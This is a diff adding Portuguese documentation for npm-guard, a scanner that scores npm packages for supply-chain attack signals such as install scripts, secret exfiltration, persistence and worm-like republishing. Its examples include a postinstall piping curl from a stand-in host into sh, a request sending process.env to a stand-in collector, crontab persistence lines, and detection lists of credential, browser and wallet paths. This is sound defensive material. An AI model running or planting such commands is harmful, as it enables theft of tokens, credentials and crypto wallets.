@@ -1,0 +1,309 @@
+# O que cada alerta significa
+
+🇺🇸 [English version](ALERTS.md)
+
+Cada sinal soma pontos, até o limite de 100. **BAIXO** vai até 24, **MÉDIO** de 25 a 49 e **ALTO** a partir de 50. Esta página explica cada sinal: o que dispara, um exemplo, quando costuma ser legítimo e o que fazer.
+
+Os exemplos de código são ilustrativos e inertos: mostram o padrão que o analisador procura, não código real de ataque.
+
+**Antes de tudo:**
+- **Um alerta pede revisão, não prova que o pacote é malicioso.** Ferramentas de build, CLIs e bibliotecas nativas fazem coisas parecidas com as de um ataque.
+- **O que mais pesa é a mudança.** Num PR, ou quando há versão anterior para comparar, o npm-guard só pontua o que é **novo**. Um `esbuild` que sempre executou processos não alerta a cada atualização; um pacote de formatação de datas que passa a executar, sim.
+- **Para revisar**, veja o código em `https://www.npmjs.com/package/<nome>?activeTab=code` e compare as versões. O arquivo e a linha de cada achado aparecem na saída do terminal e no `--json`.
+- **Depois de revisar**, aprove com `npm-guard allow pacote@versão` e faça commit do `.npm-guard.json`. A aprovação vale só para aquela versão.
+
+**Índice:**
+[Integridade](#integridade) ·
+[Publicação](#publicação) ·
+[Metadados](#metadados) ·
+[Script de instalação](#script-de-instalação) ·
+[Execução de código](#execução-de-código) ·
+[Roubo de dados](#roubo-de-dados) ·
+[Malware que se espalha](#malware-que-se-espalha) ·
+[Código escondido](#código-escondido) ·
+[Comportamento novo](#comportamento-novo) ·
+[Fora do registry](#fora-do-registry)
+
+---
+
+## Integridade
+
+Sinais de que o que vai ser instalado **não é** o que foi publicado. A allowlist não silencia nenhum deles.
+
+### `integrity-mismatch`
+**50 pontos.** O hash do tarball baixado não confere com o que o registry diz ter publicado.
+
+- **Exemplo:** um proxy ou espelho do registry entrega um arquivo diferente do original.
+- **Legítimo quando:** praticamente nunca. Pode ser um espelho corporativo desatualizado.
+- **O que fazer:** não instale. Confira a rede, o registry configurado no `.npmrc` e se há proxy no caminho.
+
+### `lock-mismatch`
+**50 pontos.** O hash (`integrity`) gravado no lockfile é diferente do publicado no registry para essa versão.
+
+- **Exemplo:** um PR troca o `integrity` de `lodash@4.17.21` no `package-lock.json` pelo hash de outro tarball.
+- **Legítimo quando:** quase nunca. Pode aparecer se o pacote foi despublicado e republicado.
+- **O que fazer:** apague o trecho do lockfile e gere de novo (`npm install`). Num PR de outra pessoa, desconfie.
+
+### `lock-url-mismatch`
+**50 pontos.** O lockfile manda baixar um tarball (`resolved`) diferente do publicado para essa versão.
+
+- **Exemplo:** `"resolved": "https://registry.npmjs.org/outro-pacote/-/outro-pacote-1.0.0.tgz"` na entrada do `lodash`. O npm-guard analisaria o `lodash` verdadeiro, mas o npm instalaria o outro.
+- **Legítimo quando:** quase nunca. Registries próprios aparecem como "fora do registry", não aqui.
+- **O que fazer:** igual ao `lock-mismatch`.
+
+---
+
+## Publicação
+
+Sinais de **como** a versão foi publicada. Contas roubadas costumam publicar do computador do atacante, sem o CI.
+
+### `provenance-lost`
+**30 pontos.** As versões anteriores tinham o selo de _provenance_ (publicadas pelo CI, com atestação) e esta não tem.
+
+- **Exemplo:** a `1.14.0` saiu pelo GitHub Actions com provenance e a `1.14.1` foi publicada à mão. Foi o que aconteceu no ataque ao `axios` em 2026.
+- **Legítimo quando:** o mantenedor publicou do próprio computador por algum motivo (CI quebrado, release urgente).
+- **O que fazer:** confira no repositório do projeto se a release existe e se o changelog bate. Se não houver tag nem release correspondente, desconfie.
+
+### `new-publisher`
+**15 pontos.** Publicada por uma conta que nunca tinha publicado este pacote.
+
+- **Exemplo:** `event-stream@3.3.5` foi publicada por um mantenedor novo, que adicionou a dependência maliciosa.
+- **Legítimo quando:** o projeto ganhou um mantenedor novo ou trocou a conta que publica.
+- **O que fazer:** veja no repositório se a pessoa faz parte do projeto.
+
+---
+
+## Metadados
+
+Sinais fracos sozinhos, que somam com os outros.
+
+### `new-package`
+**15 pontos.** O pacote foi criado há menos de 30 dias.
+
+- **Legítimo quando:** quase sempre. Pacotes novos aparecem todo dia.
+- **O que fazer:** junto de outros sinais, olhe com mais atenção.
+
+### `typosquat`
+**30 pontos.** O nome é muito parecido com o de um pacote popular (`expresss`, `reqeusts`, `lodahs`).
+
+- **Legítimo quando:** forks e adaptadores com nomes parecidos. Pacotes antigos ou muito baixados não recebem este sinal.
+- **O que fazer:** confira se você quis mesmo instalar este pacote, e não o popular. Este sinal não é aceito pelo `baseline`.
+
+### `low-downloads`
+**10 pontos.** Menos de 500 downloads por semana.
+
+### `no-repo`
+**10 pontos.** O `package.json` não declara repositório: não há onde conferir o código-fonte.
+
+### `deprecated`
+**5 pontos.** A versão foi marcada como _deprecated_ pelo mantenedor.
+
+---
+
+## Script de instalação
+
+`preinstall`, `install` e `postinstall` rodam sozinhos no `npm install`, antes de qualquer revisão. É por onde a maioria dos ataques executa.
+
+### `install-script`
+**25 pontos.** O pacote tem script de instalação (ou ele mudou desde a versão anterior).
+
+- **Exemplo:** `"postinstall": "node setup.js"`.
+- **Legítimo quando:** pacotes nativos que compilam ou baixam binários (`esbuild`, `sharp`, `bcrypt`), `husky`, `core-js`.
+- **O que fazer:** leia o script. Numa atualização, um script **novo** num pacote que nunca teve é o sinal mais clássico de conta roubada.
+
+### `install-script-dangerous`
+**20 pontos.** O script de instalação baixa ou executa comandos ou pacotes: `curl`, `wget`, `| sh`, `powershell`, `npx`, `npm install`, `crontab`, `npm publish`, `trufflehog`…
+
+- **Exemplo:** `"postinstall": "curl https://exemplo.invalid/p | sh"`.
+- **Legítimo quando:** raramente. Algumas ferramentas baixam binários assim.
+- **O que fazer:** não instale sem entender o que é baixado. Este sinal não é aceito pelo `baseline`.
+
+### `install-file-dangerous`
+**30 pontos.** O arquivo que o script de instalação executa baixa, decodifica ou executa comandos.
+
+- **Exemplo:** `"postinstall": "node setup.js"`, e o `setup.js` faz `require("child_process").exec(...)` ou `fetch(...)`.
+- **Legítimo quando:** instaladores de binários (`esbuild`, `puppeteer`) baixam o executável no `postinstall`.
+- **O que fazer:** abra o arquivo e veja o que ele baixa e de onde.
+
+### `opaque-install-file`
+**25 pontos.** O script de instalação executa um arquivo que não dá para ler: binário, cifrado, grande demais ou aninhado demais.
+
+- **Exemplo:** `"postinstall": "node bundle.js"` com um `bundle.js` de 6 MB, como no Shai-Hulud.
+- **O que fazer:** desconfie. Código legítimo de instalação costuma ser curto e legível.
+
+---
+
+## Execução de código
+
+### `child_process`
+**20 pontos.** O pacote executa comandos no sistema (`child_process`, `process.binding("spawn_sync")`).
+
+- **Exemplo:** `require("child_process").exec("...")`.
+- **Legítimo quando:** CLIs, ferramentas de build, `git`, compiladores.
+- **O que fazer:** numa biblioteca que não tem motivo para isso (formatação, utilidades), olhe o comando executado.
+
+### `network`
+**10 pontos.** O pacote usa rede: módulos do Node (`http`, `https`, `net`, `dns`…), `fetch`, `WebSocket` ou bibliotecas como `axios`, `got` e `node-fetch`.
+
+- **Legítimo quando:** clientes de API, SDKs, servidores.
+- **O que fazer:** numa biblioteca que não deveria falar com a rede, veja para onde vai a requisição.
+
+### `eval`
+**15 pontos.** O pacote executa código montado em tempo de execução: `eval`, `new Function`, o construtor de funções obtido sem escrever `Function`, `new Worker(código, { eval: true })`.
+
+- **Exemplo:** `eval(Buffer.from(payload, "base64").toString())`.
+- **Legítimo quando:** motores de template (`lodash.template`, `ejs`), validadores que geram código (`ajv`), bundlers.
+- **O que fazer:** veja de onde vem o texto executado. Se vem de uma string embutida e codificada, é alarme.
+
+### `code-load`
+**10 pontos.** Compila e executa código por outras portas: `vm.runInThisContext`, `module._compile`, `new vm.Script`.
+
+- **Legítimo quando:** carregadores como `jiti`, `ts-node`, `@babel/register`, `pirates`.
+
+### `decode-exec`
+**20 pontos.** No mesmo arquivo: decodifica base64 (ou decifra) **e** executa o resultado (`eval` ou passado direto a `exec`/`spawn`).
+
+- **Exemplo:** `eval(atob("Y29uc29sZS5sb2coMSk="))`.
+- **O que fazer:** é o padrão clássico de _dropper_. Decodifique a string e veja o que ela contém.
+
+### `decode-spawn`
+**10 pontos.** Decodifica base64 e usa `child_process` no mesmo arquivo, sem que um vá direto para o outro.
+
+- **Legítimo quando:** comum em ferramentas grandes (`typescript`, `esbuild`). Vale pouco por isso.
+
+---
+
+## Roubo de dados
+
+### `env-exfil`
+**25 pontos.** No mesmo arquivo: lê `process.env` inteiro, ou variáveis com nome de segredo (`*_TOKEN`, `*_KEY`, `NPM_*`, `AWS_*`, `GITHUB*`), **e** usa rede.
+
+- **Exemplo:** `https.request({ host: "coletor.invalid" }).end(JSON.stringify(process.env))`.
+- **Legítimo quando:** SDKs que leem a própria chave (`process.env.STRIPE_KEY`) e chamam a própria API.
+- **O que fazer:** veja quais variáveis são lidas e para onde vão. Mandar o ambiente inteiro para fora nunca é legítimo.
+
+### `sensitive-path`
+**25 pontos.** O código cita arquivos de credenciais: `~/.ssh`, `id_rsa`, `~/.npmrc`, `~/.aws`, `~/.kube`, `~/.gnupg`, `.git-credentials`, `.bash_history`.
+
+- **Exemplo:** `fs.readFileSync(os.homedir() + "/.npmrc")`.
+- **Legítimo quando:** ferramentas de deploy, clientes de SSH e de nuvem, o próprio npm.
+- **O que fazer:** junto de `network`, é o padrão de roubo de tokens (nx s1ngularity, Shai-Hulud).
+
+### `browser-credentials`
+**30 pontos.** O código cita onde o navegador guarda senhas, cookies e cartões, ou a chave que os decifra:
+- **Chrome, Edge, Brave, Opera e Vivaldi:** `Login Data`, `Web Data`, `Cookies`, `Local State`;
+- **Firefox:** `logins.json`, `key4.db`, `cookies.sqlite`;
+- **Safari:** `Cookies.binarycookies`;
+- **A chave que decifra:** o Keychain do macOS ("Chrome Safe Storage", `security find-generic-password`), a DPAPI do Windows e o `secret-tool` do Linux.
+
+- **Exemplo:** `fs.copyFileSync(path.join(perfil, "Login Data"), tmp)`.
+- **Legítimo quando:** raramente. Ferramentas que importam cookies do navegador (`chrome-cookies-secure`). Abrir o navegador com um perfil (puppeteer, playwright) não dispara.
+- **O que fazer:** numa biblioteca que não é sobre navegador, trate como roubo de credenciais.
+
+### `wallet-path`
+**30 pontos.** O código cita dados de carteiras de criptomoedas:
+- **Extensões de navegador:** MetaMask, Phantom, Coinbase Wallet, Trust, Binance, TronLink, Ronin, Rabby;
+- **Carteiras de desktop:** Exodus, Electrum, Atomic, keystore do Ethereum, `solana/id.json`.
+
+- **Exemplo:** `fs.readdirSync(perfil + "/Local Extension Settings/nkbihfbeogaeaoehlefnkodbefgpgknn")`.
+- **Legítimo quando:** quase nunca fora de ferramentas de carteira. Um link para a loja de extensões não dispara.
+- **O que fazer:** trate como ladrão de carteira, comum em campanhas de "entrevista de emprego falsa".
+
+### `clipboard-hijack`
+**35 pontos.** No mesmo arquivo: lê a área de transferência (`navigator.clipboard.readText`, `pbpaste`, `xclip -o`, `Get-Clipboard`, `clipboardy`) **e** tem um endereço de carteira embutido.
+
+- **Exemplo:** lê o que foi copiado e, se parece um endereço de Ethereum, troca pelo do atacante.
+- **O que fazer:** trate como malware. Não há motivo legítimo para uma biblioteca fazer as duas coisas.
+
+### `wallet-addresses`
+**25 pontos.** O mesmo arquivo tem endereços embutidos de mais de uma criptomoeda (BTC, ETH, TRON, LTC, DOGE). Endereços Base58 só contam com checksum válido.
+
+- **Exemplo:** o código injetado no `chalk` e no `debug` em 2025 tinha listas de endereços de várias redes para trocar o destino de pagamentos.
+- **Legítimo quando:** raramente. Bibliotecas de web3, com endereços de contrato de uma rede só, não disparam.
+
+### `persistence`
+**25 pontos.** O código mexe com a inicialização do sistema, para rodar de novo depois:
+- **Agendadores:** `crontab`, `schtasks /create`, `launchctl load`, `systemctl enable`;
+- **Pastas de inicialização:** LaunchAgents, systemd, autostart, pasta Startup do Windows;
+- **Registro do Windows:** a chave `CurrentVersion\Run`;
+- **Shell:** `~/.bashrc`, `~/.zshrc`, `~/.profile`.
+
+- **Exemplo:** `exec("(crontab -l; echo '@reboot node ~/.x.js') | crontab -")`.
+- **Legítimo quando:** CLIs que instalam _completion_ no `.bashrc` (o `nx` faz isso), ferramentas de auto-start de apps (`auto-launch`).
+- **O que fazer:** veja o que é gravado. Uma biblioteca comum não tem motivo para se agendar.
+
+---
+
+## Malware que se espalha
+
+O padrão do **Shai-Hulud** (2025): com o token do npm de quem instalou, o malware lista os pacotes dessa pessoa, injeta um `postinstall` em cada um e republica.
+
+### `worm-publish`
+**50 pontos (ALTO sozinho).** No mesmo arquivo:
+- **publica no npm:** `npm publish`, `pnpm publish`, `yarn npm publish`, ou `spawn`/`execa` do gerenciador com `publish`;
+- **e** busca os pacotes de um mantenedor (`/-/v1/search?text=maintainer:`) ou reescreve o script de instalação de um `package.json` (`pkg.scripts.postinstall = ...`).
+
+- **Legítimo quando:** não há caso conhecido. Ferramentas de release (semantic-release, release-it, lerna, changesets) publicam, mas não fazem nenhuma das duas coisas.
+- **O que fazer:** trate como malware. Se ele rodou, troque o token do npm e confira se seus pacotes ganharam versões que você não publicou.
+
+### `github-backdoor`
+**40 pontos.** O código registra a máquina como _runner_ do GitHub Actions (`/actions/runners/registration-token`, `config.sh --url`/`--token`), como no Shai-Hulud 2.0, ou monta um workflow com `toJSON(secrets)`, que imprime todos os segredos do repositório.
+
+- **Legítimo quando:** ferramentas de gestão de runners. Clientes da API que só listam as rotas (`@octokit`) não disparam.
+- **O que fazer:** se rodou, confira **Settings → Actions → Runners** e os workflows dos seus repositórios.
+
+### `secret-scanner`
+**25 pontos.** Usa o TruffleHog ou o Gitleaks, ferramentas que vasculham o disco atrás de segredos. O Shai-Hulud baixava o TruffleHog para achar tokens.
+
+- **Legítimo quando:** pacotes de segurança que integram essas ferramentas a hooks de git.
+
+---
+
+## Código escondido
+
+### `obfuscation`
+**25 pontos.** Identificadores no estilo `_0x4a3f`, típicos de ofuscadores.
+
+- **Exemplo:** `var _0x1a2b=["child_process","exec"];require(_0x1a2b[0])[_0x1a2b[1]](...)`.
+- **Legítimo quando:** raramente em pacotes de código aberto. Alguns produtos comerciais ofuscam o próprio código.
+- **O que fazer:** numa versão nova de um pacote que nunca foi ofuscado, é alarme (`chalk`/`debug`, 2025).
+
+### `encoded-blob`
+**10 pontos.** Strings longas em base64 ou hexadecimal, ou de entropia alta. Só conta quando não há `obfuscation`.
+
+- **Legítimo quando:** comum: tabelas de dados, fontes, WebAssembly e imagens embutidas.
+
+### `too-deep`
+**10 pontos.** O arquivo é aninhado demais para a análise por AST e foi lido só como texto. O que o texto mostra pontua à parte.
+
+- **Legítimo quando:** código gerado com cadeias enormes. Também é um jeito de esconder código do analisador.
+
+### `skipped-file`
+**20 pontos.** Arquivo JS grande demais para analisar (mais de 5 MB). Numa atualização, só pontua se o arquivo é novo ou mudou.
+
+- **Legítimo quando:** bundles grandes (`typescript`, `next`).
+- **O que fazer:** se o arquivo é novo e o script de instalação o executa, desconfie.
+
+---
+
+## Comportamento novo
+
+### `new-child_process`, `new-network`, `new-sensitive-path`, `new-browser-credentials`, `new-wallet-path`, `new-persistence`, `new-npm-publish`, `new-obfuscation`
+**30 pontos cada.** A versão nova passou a fazer algo que a anterior não fazia, em nenhum arquivo.
+
+- **Exemplo:** `widget@1.0.1` passou a usar `network` e `sensitive-path`; a `1.0.0` não usava nenhum dos dois.
+- **Legítimo quando:** a versão nova ganhou uma funcionalidade que justifica (um cliente HTTP que passa a usar `undici`, uma CLI que ganha telemetria).
+- **O que fazer:** leia o changelog e o diff entre as versões. Este é o sinal mais útil num PR de atualização.
+
+O diff é por pacote, não por arquivo: um comportamento que o pacote já tinha em algum arquivo não pontua de novo quando aparece em outro.
+
+---
+
+## Fora do registry
+
+Não é um sinal com pontos: aparece à parte, no topo do comentário do PR.
+
+Uma dependência que **passa a vir de fora do registry npm** (o `resolved` trocado por uma URL própria, um repositório git, um tarball solto) não pode ser analisada. Trocar a origem de um pacote no lockfile é um jeito clássico de injetar código por um PR (_lockfile injection_). Por isso esse alerta reprova o `--fail-on`.
+
+- **Legítimo quando:** o projeto passou a usar um fork no GitHub ou um registry privado de propósito.
+- **O que fazer:** confira a URL. Se for intencional, aprove com `npm-guard allow pacote@versão`.
